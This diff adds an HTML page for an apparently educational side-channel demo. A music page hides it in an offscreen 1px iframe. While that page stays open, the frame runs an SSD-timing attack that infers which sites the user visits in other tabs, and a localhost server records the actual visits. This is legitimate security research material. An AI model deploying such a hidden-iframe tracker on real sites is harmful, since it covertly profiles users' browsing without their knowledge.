@@ -1,0 +1,59 @@
+<!doctype html>
+<!--
+  숨은 "긴 측정" 페이지 (교육용 데모, localhost 전용).
+  demo_music.html이 화면 밖 1px iframe으로 이걸 불러온다. 음악 페이지가 열려 있는 동안
+  이 iframe이 SSD를 계속 측정하고, 서버는 사용자가 "다른 탭에서" 연 사이트들의 실제
+  방문 시각을 정답으로 기록한다. 결과는 로컬 서버에만 저장된다(외부 전송 없음).
+  긴 측정은 SharedArrayBuffer로 멈추므로 cross-origin isolation이 필요하다
+  (서버가 COOP/COEP 헤더를 주므로 이 서버에서 열면 만족).
+-->
+<meta charset="utf-8" />
+<title>·</title>
+<script src="/attacker.js"></script>
+<script>
+  const say = (type, extra) => {
+    try { parent.postMessage({ frost: true, type, ...extra }, "*"); } catch (e) {}
+  };
+  const post = (p, b) =>
+    fetch(p, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(b || {}) });
+
+  (async () => {
+    const q = new URLSearchParams(location.search);
+    const sizeGB = parseFloat(q.get("sizeGB")) || 30;
+    const maxSec = parseFloat(q.get("sec")) || 120;
+
+    if (!crossOriginIsolated) {
+      say("error", { msg: "cross-origin isolated가 아니라 측정을 멈출 수 없습니다. 이 서버(localhost:8000)에서 여세요." });
+      return;
+    }
+    try {
+      // 서버가 측정용 Chrome의 탭들을 지켜보며 실제 방문을 기록한다(사이트는 서버가 열지 않음).
+      const start = await post("/long/start", {});
+      const started = await start.json();
+      if (!start.ok) { say("error", { msg: started.error }); return; }
+      const longId = started.longId;
+
+      const stop = new Int32Array(new SharedArrayBuffer(4));
+      const timer = setTimeout(() => Atomics.store(stop, 0, 1), maxSec * 1000);
+      // 부모(음악 페이지)의 정지 버튼
+      window.addEventListener("message", (e) => {
+        if (e.data && e.data.frostStop) { Atomics.store(stop, 0, 1); clearTimeout(timer); }
+      });
+
+      say("status", { msg: "측정 시작: 다른 탭에서 평소처럼 돌아다니세요." });
+      const result = await runAttack({
+        label: q.get("label") || "demo_long",
+        sizeGB, durationMs: Infinity, preload: false,
+        session: new Date().toLocaleDateString("sv-SE"),
+        stopFlag: stop,
+        onMeasureStart: () => post("/long/measuring", { longId }),
+        onStatus: (msg) => say("status", { msg }),
+        extra: { longId },
+      });
+      clearTimeout(timer);
+      say("done", { visits: result.visits || [] });
+    } catch (e) {
+      say("error", { msg: e.message });
+    }
+  })();
+</script>
